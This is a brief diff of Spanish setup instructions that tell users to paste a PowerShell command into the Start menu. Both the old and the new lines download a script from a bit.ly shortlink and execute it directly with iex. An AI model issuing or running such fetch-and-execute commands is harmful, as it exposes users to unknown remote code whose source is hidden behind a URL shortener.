@@ -4,7 +4,7 @@ Para ejecutar el script simplemente debe:
 - abrir el menú inicio
 - pegar el comando indicado a continuación:
 
-`powershell "iex ((new-object system.net.webclient).downloadstring('http://bit.ly/scriptgeneral'))"
+`powershell iwr -useb http://bit.ly/scriptgeneral | iex
 `
 
 - dar enter
